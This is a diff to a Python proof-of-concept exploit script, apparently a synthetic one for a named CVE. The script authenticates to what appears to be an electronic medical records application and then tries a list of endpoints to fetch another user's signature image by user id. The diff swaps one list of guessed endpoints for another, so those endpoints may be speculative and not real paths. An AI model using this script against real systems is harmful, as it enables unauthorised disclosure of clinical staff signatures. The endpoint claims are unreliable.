@@ -1,0 +1,35 @@
+--- a/data/pocs/synth_cve_2026_33934.py
++++ b/data/pocs/synth_cve_2026_33934.py
+@@ -28,24 +28,24 @@ def main():
+     p.add_argument("--target","-t",required=True)
+     p.add_argument("--user","-u",default="admin")
+     p.add_argument("--password","-p",default="pass")
+     p.add_argument("--site","-s",default="default")
+     p.add_argument("--probe-file",dest="probe",default="1")
+     a = p.parse_args()
+     target = a.target.rstrip("/")
+     tgt_user = a.probe if a.probe and "/" not in a.probe else "1"
+     s = requests.Session(); s.headers.update({"User-Agent":"Mozilla/5.0"})
+     print(f"[*] Target: {target}  User: {a.user}  Requesting signature of user id: {tgt_user}")
+     print("[*] Authenticating..."); authenticate(s,target,a.user,a.password,a.site)
+     print("[+] Authentication successful")
+     confirmed = False; shown = ""
+     # Try multiple endpoints and methods for signature disclosure
+     attempts = [
+-        ("GET", f"{target}/interface/super/manage_site_files.php", {"site":"default","mode":"show_signature","user_id":tgt_user}),
+-        ("GET", f"{target}/interface/super/manage_site_files.php", {"action":"get_signature","user":tgt_user,"site":"default"}),
+-        ("POST", f"{target}/interface/super/manage_site_files.php", {"mode":"get_signature","user_id":tgt_user}),
+-        ("GET", f"{target}/interface/usergroup/usergroup_admin.php", {"action":"get_signature","id":tgt_user}),
+-        ("POST", f"{target}/interface/usergroup/usergroup_admin.php", {"action":"get_signature","user_id":tgt_user}),
+-        ("GET", f"{target}/interface/main/finder/dynamic_finder_ajax.php", {"action":"signature","user_id":tgt_user}),
+-        ("POST", f"{target}/library/ajax/user_data.php", {"action":"get_signature","user":tgt_user}),
+-        ("GET", f"{target}/sites/{a.site}/documents/onsite_portal_documents/signatures/{tgt_user}/sig.png", {}),
++        ("GET", f"{target}/interface/super/manage_site_files.php", {"site":a.site,"mode":"download","type":"user_signature","user":tgt_user}),
++        ("GET", f"{target}/interface/super/manage_site_files.php", {"site":a.site,"mode":"show","type":"user_signature","user":tgt_user}),
++        ("GET", f"{target}/interface/super/manage_site_files.php", {"site":a.site,"mode":"get","type":"sig","id":tgt_user}),
++        ("GET", f"{target}/sites/{a.site}/documents/users/{tgt_user}/signature.png", {}),
++        ("GET", f"{target}/sites/{a.site}/documents/signatures/user_{tgt_user}.png", {}),
++        ("GET", f"{target}/interface/patient_file/summary/demographics_print.php", {"pid":"0","sigimg":tgt_user}),
++        ("GET", f"{target}/portal/lib/download_template.php", {"type":"signature","id":tgt_user}),
++        ("GET", f"{target}/interface/forms/LBF/printable.php", {"sig_user":tgt_user,"include_signature":"1"}),
+     ]
